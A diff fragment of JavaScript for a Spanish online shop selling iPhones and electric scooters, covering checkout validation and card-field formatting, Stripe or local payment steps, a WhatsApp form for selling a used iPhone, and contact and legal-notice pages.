+  eMail: v => !v.trim() ? 'Escribe tu email: ahí te llega la confirmación del pedido.' : !/^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/.test(v.trim()) ? 'Este email no parece correcto. Revísalo (por ejemplo, nombre@gmail.com).' : '',
+  eTel: v => !v.trim() ? 'Escribe tu móvil, por si hay que avisarte de la entrega.' : !/^[67]\d{8}$/.test(movil(v)) ? 'Escribe un móvil español de 9 cifras (empieza por 6 o 7).' : '',
+  eDir: v => v.trim().length < 5 ? 'Escribe la calle, el número y, si hace falta, el piso y la puerta.' : '',
+  eCp: v => { const c = v.trim(); return !/^\d{5}$/.test(c) ? 'El código postal tiene 5 cifras.' : !provCP(c) ? 'Este código postal no existe. Revísalo.' : fueraPeninsula(c) ? 'Solo enviamos a la península: de momento no llegamos a Baleares, Canarias, Ceuta ni Melilla.' : ''; },
+  eCiu: v => v.trim().length < 2 ? 'Escribe tu localidad.' : '',
+  eProv: v => v.trim().length < 2 ? 'Escribe tu provincia.' : '',
+  dTit: v => v.replace(/[^\p{L}]/gu, '').length < 2 ? 'Escribe el nombre del titular' : '',
+  dNum: v => { const d = dig(v); return d.length < largoNum(d) ? 'Número de tarjeta incompleto' : d.length > largoNum(d) || !luhn(d) ? 'Número de tarjeta no válido' : ''; },
+  dCad: v => {
+    const d = dig(v);
+    if (d.length < 4) return 'Fecha incompleta';
+    const mes = +d.slice(0, 2), an = 2000 + +d.slice(2, 4), h = new Date();
+    if (mes < 1 || mes > 12) return 'Fecha no válida';
+    if (an < h.getFullYear() || (an === h.getFullYear() && mes < h.getMonth() + 1)) return 'Tarjeta caducada';
+    return '';
+  },
+  dCvc: v => dig(v).length < largoCvc() ? 'CVC incompleto' : dig(v).length > largoCvc() ? 'Este CVC lleva ' + largoCvc() + ' cifras' : ''
+};
+function marcar(el, msg) {
+  el.classList.toggle('bad', !!msg);
+  if (msg) el.setAttribute('aria-invalid', 'true'); else el.removeAttribute('aria-invalid');
+  const e = $('#' + el.id + 'E');
+  if (e && e.textContent !== msg) e.textContent = msg;
+}
+/* forzar: enseña también el error de un campo vacío (al pulsar «Continuar al pago») */
+function validar(id, forzar) {
+  const el = $('#' + id);
+  if (!el || !VALIDA[id]) return true;
+  const msg = VALIDA[id](el.value);
+  if (forzar || el.value.trim() !== '' || el.getAttribute('aria-invalid')) marcar(el, msg);
+  return !msg;
+}
+/* reescribe un campo con formato sin que el cursor salte al final */
+function formatear(el, f) {
+  const v0 = el.value, pos = el.selectionStart == null ? v0.length : el.selectionStart;
+  const nDig = dig(v0.slice(0, pos)).length, v = f(v0);
+  if (v === v0) return;
+  el.value = v;
+  let i = 0;
+  for (let d = 0; i < v.length && d < nDig; i++) if (/\d/.test(v[i])) d++;
+  if (document.activeElement === el) el.setSelectionRange(i, i);
+}
+/* ---------- campos de la tarjeta: formato automático mientras se escribe ----------
+   American Express (empieza por 34 o 37): 15 cifras y CVC de 4. El resto: 16 cifras y CVC de 3. */
+const esAmex = d => /^3[47]/.test(d);
+const largoNum = d => esAmex(d) ? 15 : 16;
+const largoCvc = () => esAmex(dig(($('#dNum') || {}).value)) ? 4 : 3;
+const luhn = d => { let s = 0; for (let i = 0; i < d.length; i++) { let n = +d[d.length - 1 - i]; if (i % 2) { n *= 2; if (n > 9) n -= 9; } s += n; } return d.length > 0 && s % 10 === 0; };
+/* qué caracteres puede escribir la persona en cada campo, cuántos como máximo y cómo se presentan.
+   pre: retoques antes de presentar (en la caducidad, un 5 de primer dígito es «05») */
+const FORMATO_TARJETA = {
+  dTit: {vale: /(?![ºª])[\p{L}\p{M} '’-]/u, max: () => 26, fmt: s => s},   // letras (con tildes y ñ), espacios, guiones y apóstrofes; «º» y «ª» no
+  dNum: {vale: /\d/, max: () => 16, sep: true, fmt: d => d.replace(/(\d{4})(?=\d)/g, '$1 ')},
+  dCad: {vale: /\d/, max: () => 4, sep: true,
+    pre: (txt, antes, borra, v0, tipo) => {
+      /* pegada o rellenada por el navegador: 8/29, 08-2029, 08/2029, 082029 → 08/29 */
+      if (!borra && (!tipo || PEGADO.test(tipo))) {
+        const m = v0.match(/^\s*(\d{1,2})\s*[\/.\-\s]\s*(\d{2}|\d{4})\s*$/) || v0.match(/^\s*(0[1-9]|1[0-2])(20\d\d)\s*$/);
+        if (m) { txt = m[1].padStart(2, '0') + m[2].slice(-2); return [txt, txt]; }
+      }
+      /* un mes no puede empezar por 2-9: «7» es «07/» (y «730» pegado de golpe es «07/30») */
+      if (!borra && /^[2-9]/.test(txt) && (txt.length === 1 || (txt.length === 3 && antes.length === 3))) { txt = '0' + txt; antes = '0' + antes; }
+      return [txt, antes];
+    },
+    fmt: (d, borra) => d.length > 2 ? d.slice(0, 2) + '/' + d.slice(2) : d.length === 2 && !borra ? d + '/' : d},
+  dCvc: {vale: /\d/, max: largoCvc, fmt: d => d}
+};
+const PEGADO = /^insert(FromPaste|FromDrop|ReplacementText)$/;
+const soloValidos = (s, re) => [...s].filter(c => re.test(c)).join('');
+/* limpia y presenta el campo sin que el cursor salte al final. Lo que no vale (letras en el número, números
+   en el titular...) no llega a aparecer; al pegar, se limpia y se presenta igual */
+function ajustarTarjeta(el, ev) {
+  const f = FORMATO_TARJETA[el.id], v0 = el.value, prev = el.dataset.prev || '';
+  const pos = el.selectionStart == null ? v0.length : el.selectionStart;
+  const tipo = (ev && ev.inputType) || el._tipo || '', sel = el._sel;
+  el._tipo = el._sel = null;
+  const conCursor = !sel || sel[0] === sel[1];   // sin nada seleccionado
+  const borra = /^delete/.test(tipo) || (!tipo && v0.length < prev.length);
+  let antes = soloValidos(v0.slice(0, pos), f.vale), txt = soloValidos(v0, f.vale);
+  /* se ha borrado solo un espacio o la «/»: se borra también la cifra de al lado (si no, parecería que la tecla no va).
+     La «/» del final de la caducidad («08/») sí se borra sola */
+  if (f.sep && borra && conCursor && txt === soloValidos(prev, f.vale)) {
+    if (tipo === 'deleteContentForward') txt = txt.slice(0, antes.length) + txt.slice(antes.length + 1);
+    else if (antes.length && antes.length < txt.length) { txt = txt.slice(0, antes.length - 1) + txt.slice(antes.length); antes = antes.slice(0, -1); }
+  }
+  if (f.pre) [txt, antes] = f.pre(txt, antes, borra, v0, tipo);
+  /* el campo ya estaba lleno: lo que se escribe de más no entra (no empuja fuera la última cifra) */
+  if (!borra && txt.length > f.max() && soloValidos(prev, f.vale).length >= f.max()) {
+    el.value = prev;
+    const c = sel ? sel[0] : Math.max(0, pos - (v0.length - prev.length));
+    if (document.activeElement === el) el.setSelectionRange(c, c);
+    return;
+  }
+  txt = txt.slice(0, f.max());
+  const n = Math.min(antes.length, txt.length), v = f.fmt(txt, borra);
+  if (v !== v0) el.value = v;
+  el.dataset.prev = v;
+  let i = 0;
+  for (let k = 0; i < v.length && k < n; i++) if (f.vale.test(v[i])) k++;
+  if (!borra) while (i < v.length && !f.vale.test(v[i])) i++;   // al escribir, el cursor salta el espacio o la «/» que se acaba de poner
+  if (document.activeElement === el && (v !== v0 || el.selectionStart !== i)) el.setSelectionRange(i, i);
+}
+/* «Comprar y pagar» con los campos de tarjeta bien: lleva a CONFIG.paginaTrasPagar. Los datos de la tarjeta se borran
+   antes de salir y nunca van en la dirección */
+function irTrasPagar(p) {
+  const destino = String(CONFIG.paginaTrasPagar || '').trim();
+  if (!destino) return;
+  let url;
+  try { url = new URL(destino, location.href); } catch (e) { return; }
+  if (!/^(https?|file):$/.test(url.protocol)) return;   // solo páginas web o archivos (nada de «javascript:»)
+  const d = CONFIG.datosTrasPagar || {};
+  if (d.producto) url.searchParams.set('producto', p.id);
+  if (d.nombreProducto) url.searchParams.set('articulo', titulo(p));
+  if (d.total) url.searchParams.set('total', ((cts(p.precio) + envioC(p)) / 100).toFixed(2));
+  limpiarPago();
+  if (CONFIG.abrirEnPestanaNueva) window.open(url.href, '_blank', 'noopener');
+  else location.href = url.href;
+}
+/* el botón de pagar solo se puede usar con los cuatro campos completos y bien */
+const tarjetaOk = () => CAMPOS_PAGO.every(id => { const el = $('#' + id); return el && !VALIDA[id](el.value); });
+const fmtMovil = v => dig(v).slice(0, 9).replace(/^(\d{3})(\d{1,3})?(\d{1,3})?$/, (m, a, b, c) => [a, b, c].filter(Boolean).join(' '));
+const BTN_PAGAR = t => icCard(20) + `<span>Comprar y pagar <span class="nw">${t}</span></span>`;
+const resumenEnvio = () => { const t = k => esc(String(compra.env[k] || '').trim());
+  return `<b>${t('eNom')}</b><br>${t('eDir')}, ${t('eCp')} ${t('eCiu')} (${t('eProv')})<br>${t('eMail')} · ${esc(fmtMovil(movil(compra.env.eTel)))}`; };
+
+function vComprar(id) {
+  const p = PRODUCTOS.find(x => x.id === id);
+  if (!p) return vProducto(id);
+  if (compra.id !== p.id) compra = {id: p.id, paso: 1, env: {}, procesando: false};
+  const crumb = `<div class="crumb"><a href="#inicio">Inicio</a> › <a href="#catalogo/${p.cat}">${CAT[p.cat]}</a> › <a href="#producto/${p.id}">${esc(titulo(p))}</a> › Comprar</div>`;
+  if (p.vendido) return `<section class="g sec" style="padding-top:clamp(20px,3vw,36px)"><div class="in">${crumb}
+    <h1>Este producto ya está vendido</h1><p class="lead">${esc(titulo(p))} ya no está disponible. Pregúntanos por uno parecido: a veces nos llega género que aún no está en la web.</p>
+    <div class="btns"><a class="btn p" href="#catalogo/${p.cat}">Ver ${{iphone: 'iPhones', patinete: 'patinetes', accesorio: 'accesorios'}[p.cat]}</a><a class="btn w" href="${wa('Hola, he visto que ' + titulo(p) + ' está vendido. ¿Tenéis algo parecido?')}" ${NB}>${waIco(20)}Pregúntanos por uno parecido</a></div>
+  </div></section>`;
+  const pat = p.cat === 'patinete', modo = modoPago(p), tarjeta = modo === 'tarjeta', p2 = tarjeta && compra.paso === 2;
+  const total = totalTxt(p), pz = plazo(p);
+  const estado = p.cat === 'accesorio' ? 'Nuevo' : [TIPO[p.tipo], 'Estado: ' + p.estado].filter(Boolean).join(' · ');
+  const oculto = tarjeta && !p2 ? ' hidden' : '';
+  /* resumen: a la derecha en el ordenador, arriba en el móvil */
+  const resumen = `<aside class="panel cosum" aria-label="Resumen del pedido">
+        <div class="pic">${pic(p)}</div>
+        <div>
+          <div class="name">${esc(titulo(p))}</div>
+          <div class="spec">${esc(estado)}</div>
+          ${pat ? dgtChip(p) : ''}
+          <div class="gar">${icShield(14)}<span>${esc(p.cat === 'accesorio' ? '3 años de garantía' : garantia(p))}</span></div>
+        </div>
+        <div class="sum"><div><span>Precio</span><span>${eur(p.precio)}</span></div><div><span>Envío a domicilio</span><span>${envioTxt(p)}</span></div><div class="tot"><span>Total<small>IVA incluido</small></span><span>${total}</span></div></div>
+        ${pz ? `<p class="eta">${icTruck(18)}<span>Entrega estimada: <b>${esc(pz)}</b> desde el pago. Solo península.</span></p>` : ''}
+      </aside>`;
+  const pagar = `<div class="panel pay" id="coAct"${oculto}>
+          <label class="check"><input type="checkbox" id="coOk" required aria-describedby="coHint"><span>He leído y acepto las <a href="#legal/condiciones">condiciones de venta</a> y la <a href="#legal/privacidad">política de privacidad</a>.</span></label>
+          <button type="button" class="btn p full" id="coPay" disabled aria-describedby="coHint"${modo === 'stripe' ? ` data-url="${esc(enlaceStripe(p.pago, p.id))}"` : ''}>${BTN_PAGAR(total)}</button>
+          <p class="small" id="coHint"></p>
+        </div>`;
+
+  /* producción: Stripe pide la tarjeta y la dirección en su página segura */
+  if (modo === 'stripe') return `<section class="g sec" style="padding-top:clamp(20px,3vw,36px)"><div class="in">
+    ${crumb}
+    <p class="eyebrow">Pago seguro</p>
+    <h1>Comprar</h1>
+    <div class="co">
+      ${resumen}
+      <div class="co-main">
+        <section class="panel" aria-labelledby="coEnvT"><h2 class="h3" id="coEnvT">Envío a domicilio</h2>
+          <p class="stres">Te lo enviamos a la dirección que pongas en la página de pago de Stripe (solo península).${pz ? ' Plazo orientativo: <b>' + esc(pz) + '</b> desde el pago.' : ''} Coste del envío: <b>${envioTxt(p)}</b>.</p></section>
+        ${pagar}
+      </div>
+    </div>
+  </div></section>`;
+
+  /* formulario de envío + campos de tarjeta. Los campos de tarjeta no están dentro de ningún <form> y no se envían
+     a ningún sitio: solo se presentan y se comprueban en esta página (no están conectados a ningún banco) */
+  const campo = (cid, lab, at, cl) => `<div class="f${cl ? ' ' + cl : ''}"><label for="${cid}">${lab}</label><input id="${cid}" ${at} value="${esc(compra.env[cid] || '')}" aria-describedby="${cid}E"><span class="err" id="${cid}E" aria-live="polite"></span></div>`;
+  const campoPago = (cid, lab, at, cl) => `<div class="f${cl ? ' ' + cl : ''}"><label for="${cid}">${lab}</label><input id="${cid}" ${at} autocorrect="off" spellcheck="false" aria-describedby="${cid}E"><span class="err" id="${cid}E" aria-live="polite"></span></div>`;
+  const paso1 = `<section class="panel step${p2 ? ' done' : ''}" id="st1" aria-labelledby="st1T">
+          <div class="sthead"><h2 class="h3 stp" id="st1T" tabindex="-1"><span class="sn" aria-hidden="true">1</span>Envío</h2><button type="button" class="btn s sm" id="st1Edit" data-act="editEnv"${p2 ? '' : ' hidden'}>Cambiar<span class="sr"> los datos de envío</span></button></div>
+          <p class="stres" id="st1Res"${p2 ? '' : ' hidden'}>${p2 ? resumenEnvio() : ''}</p>
+          <form class="cof" id="coEnv" novalidate aria-labelledby="st1T"${p2 ? ' hidden' : ''}>
+            ${campo('eNom', 'Nombre y apellidos', 'type="text" autocomplete="name" autocapitalize="words" enterkeyhint="next" required')}
+            ${campo('eMail', 'Email', 'type="email" inputmode="email" autocomplete="email" autocapitalize="off" spellcheck="false" enterkeyhint="next" required', 'h2')}
+            ${campo('eTel', 'Móvil', 'type="tel" inputmode="tel" autocomplete="tel" placeholder="612 345 678" enterkeyhint="next" required', 'h2')}
+            ${campo('eDir', 'Dirección (calle, número, piso y puerta)', 'type="text" autocomplete="street-address" enterkeyhint="next" required')}
+            ${campo('eCp', 'Código postal', 'type="text" inputmode="numeric" autocomplete="postal-code" maxlength="5" enterkeyhint="next" required', 'h')}
+            ${campo('eCiu', 'Localidad', 'type="text" autocomplete="address-level2" enterkeyhint="next" required', 'h')}
+            ${campo('eProv', 'Provincia', 'type="text" autocomplete="address-level1" enterkeyhint="done" required')}
+            <p class="small">Enviamos solo a la península.${pz ? ' Plazo orientativo: ' + esc(pz) + ' desde el pago.' : ''} Usamos estos datos solo para enviarte el pedido.</p>
+            <div class="payerr" id="coEnvErr" role="alert"></div>
+            <button type="submit" class="btn p full">Continuar al pago</button>
+          </form>
+        </section>`;
+  const paso2 = `<section class="panel step" id="st2" aria-labelledby="st2T"${oculto}>
+          <div class="sthead"><h2 class="h3 stp" id="st2T" tabindex="-1"><span class="sn" aria-hidden="true">2</span>Pago</h2></div>
+          <div class="cof" id="pTar" role="group" aria-label="Datos de la tarjeta">
+            ${campoPago('dTit', 'Titular de la tarjeta', 'type="text" autocomplete="cc-name" autocapitalize="words" placeholder="Nombre como aparece en la tarjeta"')}
+            ${campoPago('dNum', 'Número de la tarjeta', 'type="text" inputmode="numeric" autocomplete="cc-number" placeholder="1234 5678 9012 3456"')}
+            ${campoPago('dCad', 'Caducidad<span class="sr"> (mes y año, MM/AA)</span>', 'type="text" inputmode="numeric" autocomplete="cc-exp" placeholder="MM/AA"', 'h')}
+            ${campoPago('dCvc', 'CVC', 'type="text" inputmode="numeric" autocomplete="cc-csc" placeholder="123"', 'h')}
+          </div>
+        </section>`;
+  return `<section class="g sec" style="padding-top:clamp(20px,3vw,36px)"><div class="in">
+    ${crumb}
+    <p class="eyebrow">Compra online</p>
+    <h1>Comprar</h1>
+    <div class="co">
+      ${resumen}
+      <div class="co-main">
+        ${paso1}
+        ${paso2}
+        ${pagar}
+      </div>
+    </div>
+  </div></section>`;
+}
+/* casilla de condiciones: sin marcarla no se puede pagar (y, con los campos de tarjeta, tampoco con algún campo mal) */
+function pintarHint() {
+  const ok = $('#coOk'), p = PRODUCTOS.find(x => x.id === compra.id);
+  if (!ok || !p) return;
+  $('#coPay').disabled = !ok.checked || (modoPago(p) === 'tarjeta' && !tarjetaOk());
+  $('#coHint').textContent = modoPago(p) !== 'stripe' ? ''
+    : !ok.checked ? 'Marca la casilla de arriba para poder comprar.'
+    : 'Pasarás a la página de pago segura de Stripe. Allí pones la dirección de envío y, al terminar, vuelves a esta web.';
+}
+function pasoCompra(n) {
+  compra.paso = n;
+  const p2 = n === 2;
+  $('#coEnv').hidden = p2; $('#st1Res').hidden = !p2; $('#st1Edit').hidden = !p2;
+  $('#st1').classList.toggle('done', p2);
+  $('#st1Res').innerHTML = p2 ? resumenEnvio() : '';
+  ['#st2', '#coAct'].forEach(s => { $(s).hidden = !p2; });
+  fabTapa();
+}
+function continuarCompra() {
+  const malos = CAMPOS_ENV.filter(id => !validar(id, true));
+  $('#coEnvErr').textContent = !malos.length ? '' : malos.length === 1 ? 'Revisa el campo marcado en rojo.' : 'Revisa los ' + malos.length + ' campos marcados en rojo.';
+  if (malos.length) { $('#' + malos[0]).focus(); return; }
+  CAMPOS_ENV.forEach(id => { compra.env[id] = $('#' + id).value.trim(); });
+  pasoCompra(2);
+  $('#st2T').focus({preventScroll: true});
+  $('#st1').scrollIntoView({block: 'start'});
+}
+function editarEnvio() {
+  limpiarPago();
+  pasoCompra(1);
+  $('#eNom').focus();
+}
+function autoProvincia() {
+  const pr = $('#eProv'), n = provCP($('#eCp').value.trim());
+  if (n && (!pr.value.trim() || pr.dataset.auto === pr.value)) {
+    pr.value = n; pr.dataset.auto = n; compra.env.eProv = n;
+    if (pr.getAttribute('aria-invalid')) validar('eProv');
+  }
+}
+/* borra todos los datos de pago de la pantalla (titular, tarjeta, caducidad y CVC) */
+function limpiarPago() {
+  CAMPOS_PAGO.forEach(id => { const el = $('#' + id); if (el) { el.value = ''; el.dataset.prev = ''; marcar(el, ''); } });
+  pintarHint();
+}
+const urlGracias = () => CONFIG.urlGracias || (/^https?:$/.test(location.protocol) ? location.origin + location.pathname + '#gracias' : 'https://tu-web.es/#gracias');
+
+function vGracias() {
+  const recuerda = `<div class="note"><b>Recuerda:</b> tienes 14 días naturales desde que recibes el producto para devolverlo, y tu garantía por escrito te la damos con la factura. <a class="more" href="#legal/garantia">Garantía y devoluciones</a></div>`;
+  return `<section class="g sec"><div class="in" style="max-width:760px">
+    <div class="crumb"><a href="#inicio">Inicio</a> › Pago recibido</div>
+    <p class="eyebrow">Gracias por tu compra</p>
+    <h1>Pago recibido</h1>
+    <p class="lead">Te escribimos para confirmarte el envío. Si tienes cualquier duda, escríbenos por WhatsApp y dinos a nombre de quién está el pedido.</p>
+    <div class="btns"><a class="btn w" href="${wa('Hola, acabo de pagar un pedido en la web. Mi nombre es: ')}" ${NB}>${waIco(20)}Escribir por WhatsApp</a><a class="btn s" href="#inicio">Volver al inicio</a></div>
+    ${recuerda}
+  </div></section>`;
+}
+
+function vVende() {
+  const modelos = ['iPhone 11','iPhone 11 Pro','iPhone 12','iPhone 12 Pro','iPhone 13','iPhone 13 Pro','iPhone 14','iPhone 14 Pro','iPhone 15','iPhone 15 Pro','iPhone 16','iPhone 16 Pro','Otro'];
+  return `<section class="g pagehead"><div class="in">
+    <div class="crumb"><a href="#inicio">Inicio</a> › Vende tu iPhone</div>
+    <p class="eyebrow">Compramos tu iPhone</p>
+    <h1>Vende tu iPhone</h1>
+    <p class="lead">Rellena estos datos y te mandamos una oferta orientativa por WhatsApp. La oferta final te la confirmamos después de revisarlo.</p>
+  </div></section>
+  <section class="g sec" style="padding-top:28px"><div class="in sell">
+    <div>
+      <ol class="mini"><li><span><b>Cuéntanos</b> cómo es tu iPhone</span></li><li><span><b>Te escribimos</b> con una oferta orientativa</span></li><li><span><b>Nos lo haces llegar</b>: lo revisamos y cobras</span></li></ol>
+      <form class="form panel glow" id="sellForm" aria-label="Datos de tu iPhone">
+        <label class="f">Modelo<select id="sModelo">${modelos.map(m => `<option>${m}</option>`).join('')}</select></label>
+        <label class="f">Capacidad<select id="sCap"><option>64 GB</option><option selected>128 GB</option><option>256 GB</option><option>512 GB</option><option>1 TB</option></select></label>
+        <label class="f">Estado<select id="sEstado"><option>Como nuevo</option><option selected>Bueno</option><option>Aceptable</option><option>Con algún golpe o la pantalla rota</option></select></label>
+        <div class="f"><label for="sBat">Salud de la batería (%)</label><input id="sBat" type="number" inputmode="numeric" min="1" max="100" step="1" placeholder="Ajustes › Batería" aria-describedby="sBatHint"><span class="hint" id="sBatHint" aria-live="polite">Opcional. Un número del 1 al 100.</span></div>
+        <label class="check full"><input type="checkbox" id="sCaja"> Tengo la caja o la factura</label>
+        <label class="f full">Algo más que debamos saber<textarea id="sNota" rows="3" placeholder="Por ejemplo: cambiaron la pantalla, tiene una raya en la parte de atrás…"></textarea></label>
+        <div class="full"><p class="prevlab" id="sPrevLab">Así te llegará el mensaje</p><pre class="preview" id="sPrev" aria-labelledby="sPrevLab"></pre></div>
+        <div class="full"><a class="btn w full" id="sSend" target="_blank" rel="noopener">${waIco(20)}Pedir oferta por WhatsApp</a></div>
+      </form>
+    </div>
+    <aside class="panel">
+      <h2 class="h3">Antes de vendérnoslo</h2>
+      <ul class="list" style="margin-top:14px">
+        <li>${ok}<span>Tu DNI o NIE en vigor y ser mayor de edad. Anotamos tus datos y el IMEI, y firmas que el iPhone es tuyo.</span></li>
+        <li>${ok}<span>«Buscar mi iPhone» desactivado y la sesión de iCloud cerrada.</span></li>
+        <li>${ok}<span>El iPhone cargado, para poder revisarlo.</span></li>
+        <li>${ok}<span>Copia de tus fotos y datos: al revisarlo, lo borramos todo.</span></li>
+      </ul>
+      <p style="color:var(--mut);font-size:15px;margin:18px 0 0">Te pagamos por transferencia cuando lo revisamos o, si lo prefieres, lo descontamos de tu próximo iPhone. No compramos móviles bloqueados ni con denuncia.</p>
+    </aside>
+  </div></section>`;
+}
+function linkVende() {
+  /* la batería solo se añade al mensaje si es un número entero del 1 al 100 */
+  const bi = $('#sBat'), bv = bi.value.trim(), bn = Number(bv);
+  const batOk = /^\d{1,3}$/.test(bv) && bn >= 1 && bn <= 100;
+  const batMal = (bv !== '' || bi.validity.badInput) && !batOk;
+  bi.classList.toggle('bad', batMal);
+  if (batMal) bi.setAttribute('aria-invalid', 'true'); else bi.removeAttribute('aria-invalid');
+  const hint = $('#sBatHint'), ht = batMal ? 'Pon un número entero del 1 al 100. Mientras tanto no lo incluimos en el mensaje.' : 'Opcional. Un número del 1 al 100.';
+  hint.classList.toggle('bad', batMal);
+  if (hint.textContent !== ht) hint.textContent = ht;
+  const t = 'Hola, quiero vender mi iPhone:\n- Modelo: ' + $('#sModelo').value + '\n- Capacidad: ' + $('#sCap').value + '\n- Estado: ' + $('#sEstado').value
+    + (batOk ? '\n- Batería: ' + bn + ' %' : '') + '\n- Caja o factura: ' + ($('#sCaja').checked ? 'sí' : 'no') + ($('#sNota').value.trim() ? '\n- Nota: ' + $('#sNota').value.trim() : '');
+  $('#sSend').href = wa(t);
+  $('#sPrev').textContent = t;
+}
+
+function vNosotros() {
+  return `<section class="g sec"><div class="in">
+    <div><p class="eyebrow">Nosotros</p><h1>Quiénes somos</h1>
+      <p class="lead">En ${esc(CONFIG.nombre)} vendemos patinetes eléctricos e iPhones como nos gustaría que nos los vendieran a nosotros: revisados, explicados sin tecnicismos y con alguien al otro lado del WhatsApp si algo no va bien.</p>
+      <p style="color:var(--mut);max-width:36em">Cada iPhone pasa por nuestras manos antes de llegar a las tuyas. Y si tienes cualquier duda después de comprar, escríbenos o llámanos: no te vamos a mandar a un centro de llamadas.</p>
+      <div class="btns" style="margin-top:22px"><a class="btn p" href="#contacto">Contacto</a><a class="btn w" href="${wa('Hola, ')}" target="_blank" rel="noopener">${waIco(20)}Escríbenos</a></div></div>
+  </div></section>
+  <section class="g" style="padding-bottom:clamp(44px,7vw,92px)"><div class="in trust">
+    <div><span class="ic">${icSearch(24)}</span><span><b>Revisado a mano</b>Cada iPhone pasa nuestras pruebas antes de salir a la venta.</span></div>
+    <div><span class="ic">${icChat(24)}</span><span><b>Sin tecnicismos</b>Te lo explicamos claro, sin prisas.</span></div>
+    <div><span class="ic">${icShield(24)}</span><span><b>Garantía por escrito</b>${esc(CONFIG.garantiaPropia)} de garantía propia, además de la legal.</span></div>
+    <div><span class="ic">${icPhone(24)}</span><span><b>Siempre a mano</b>Si algo falla, escríbenos o llámanos y lo vemos.</span></div>
+  </div></section>
+  <section class="g sec" style="padding-top:0"><div class="in"><div class="head"><div><p class="eyebrow">Quién te atiende</p><h2>El equipo</h2></div></div>
+    <div class="team">${CONFIG.equipo.map(e => `<div class="person"><div class="av">${e.foto ? `<img src="${esc(e.foto)}" alt="${esc(e.nombre)}">` : esc(e.nombre.charAt(0))}</div><div><b>${esc(e.nombre)}</b><div class="spec">${esc(e.rol)}</div></div></div>`).join('')}</div>
+  </div></section>`;
+}
+
+function vContacto() {
+  return `<section class="g sec"><div class="in">
+    <div><p class="eyebrow">Contacto</p><h1>Hablamos</h1>
+      <p class="lead">Escríbenos por WhatsApp, llámanos o mándanos un email.</p>
+      <div class="chan">
+        <a href="${wa('Hola, tengo una pregunta:')}" target="_blank" rel="noopener"><span class="ic">${waIco(22)}</span><span><b>WhatsApp</b>${esc(CONFIG.telefono)}</span></a>
+        <a href="tel:+${CONFIG.whatsapp}"><span class="ic">${icPhone(22)}</span><span><b>Teléfono</b>${esc(CONFIG.telefono)}</span></a>
+        <a href="mailto:${esc(CONFIG.email)}"><span class="ic">${icMail(22)}</span><span><b>Email</b>${esc(CONFIG.email)}</span></a>
+      </div>
+      <div class="btns"><a class="btn w" href="${wa('Hola, tengo una pregunta:')}" target="_blank" rel="noopener">${waIco(20)}Escríbenos por WhatsApp</a></div>
+    </div>
+  </div></section>`;
+}
+
+/* ---------- textos legales: revísalos con un profesional ----------
+   Gastos de devolución si el cliente desiste en 14 días: mientras CONFIG.devolucionCliente esté vacío,
+   los pagas tú (es lo que dice la ley cuando la tienda no informa de otra cosa). Si quieres que los
+   pague el cliente, decídelo con tu asesor y escribe en devolucionCliente el texto con el coste
+   (en patinetes, con un importe estimado, porque no caben en un envío normal). */
+const LEGAL = {aviso: 'Aviso legal', privacidad: 'Política de privacidad', cookies: 'Política de cookies', condiciones: 'Condiciones de venta', garantia: 'Garantía y devoluciones'};
+function vLegal(page) {
+  const C = CONFIG, n = esc(C.nombre), tit = esc(C.titular), nif = esc(C.nif), dir = esc(C.direccion), mail = esc(C.email);
+  const P = {
+    aviso: ['Aviso legal', `<p>En cumplimiento de la Ley 34/2002, de servicios de la sociedad de la información y de comercio electrónico (LSSI-CE), te informamos de los datos del titular de esta web:</p>
+      <ul><li>Titular: ${tit}</li><li>NIF: ${nif}</li><li>Domicilio: ${dir}</li><li>Email: ${mail}</li><li>Teléfono: ${esc(C.telefono)}</li></ul>
+${C.registro ? '<p>' + esc(C.registro) + '</p>' : ''}
+      <h2>Uso de la web</h2><p>Los contenidos de esta web informan sobre los productos y servicios de ${n}. Los precios incluyen el IVA. Los gastos de envío se indican antes de confirmar cada pedido.</p>
+      <h2>Propiedad intelectual</h2><p>Los textos, fotos y diseño de esta web pertenecen a ${n}. iPhone es una marca de Apple Inc.; ${n} no está asociada ni patrocinada por Apple.</p>`],
+    privacidad: ['Política de privacidad', `<h2>Quién trata tus datos</h2><p>${tit} (NIF ${nif}), ${dir}. Contacto: ${mail}.</p>
+      <h2>Para qué los usamos y por qué</h2><ul><li><b>Atender tus consultas</b> por WhatsApp, teléfono o email. Base legal: tu consentimiento al escribirnos.</li><li><b>Gestionar tus pedidos</b> (preparación, cobro, envío, garantía y devoluciones). Base legal: el contrato de compraventa.</li><li><b>Facturación y obligaciones legales</b>. Base legal: obligación legal.</li><li><b>Compra de móviles usados</b>: tus datos de identidad y los del dispositivo. Base legal: el contrato y las obligaciones legales aplicables.</li></ul>
+      <h2>Cuánto tiempo los guardamos</h2><p>Lo necesario para atenderte y, después, durante los plazos que exige la ley (por ejemplo, los fiscales y los de garantía).</p>
+      <h2>Si pagas online</h2><p>El pago se hace en la página de Stripe, la entidad que procesa los pagos con ${pagoTxt()}. Stripe trata los datos del pago según su propia política de privacidad; nosotros no vemos el número completo de tu tarjeta. Stripe nos facilita tu nombre, email, teléfono y dirección (si los pide el enlace de pago) y datos limitados del pago (por ejemplo, el importe, la fecha y, si pagas con tarjeta, el tipo de tarjeta y sus últimas cifras), que usamos solo para gestionar y entregarte el pedido. Si escribes los datos de tu tarjeta en la página de compra de esta web, no se guardan ni se envían a ningún sitio: se borran al salir de la página.</p>
+      <h2>Quién más puede recibirlos</h2><p>Empresas que nos prestan servicios necesarios: mensajería para los envíos, la entidad que procesa los pagos con ${pagoTxt()} (Stripe), nuestro proveedor de alojamiento web y asesoría. Si nos escribes por WhatsApp, Meta (WhatsApp) trata tus datos según su propia política. Algunas de estas empresas pueden tratar datos fuera del Espacio Económico Europeo con las garantías que exige el RGPD.</p>
+      <h2>Tus derechos</h2><p>Puedes pedir acceso, rectificación, supresión, oposición, limitación y portabilidad de tus datos, y retirar tu consentimiento, escribiendo a ${mail}. Si crees que no hemos atendido bien tu petición, puedes reclamar ante la Agencia Española de Protección de Datos (aepd.es).</p>`],
+    cookies: ['Política de cookies', `<p>Esta web <b>no usa cookies de análisis ni de publicidad</b> y no guarda datos en tu navegador.</p>
+      <p><b>Pago con Stripe:</b> cuando pulsas para pagar, pasas a la página de pago de Stripe. Stripe usa sus propias cookies en su página, no en esta web, según su propia política de cookies. Esta web no carga ningún código de Stripe.</p>
+      <p>Si en el futuro añadimos cookies de análisis, te pediremos permiso antes con un aviso que te permitirá aceptarlas o rechazarlas con la misma facilidad.</p>`],
+    condiciones: ['Condiciones de venta', `<h2>Quién vende</h2><p>${tit}, NIF ${nif}, ${dir}.</p>
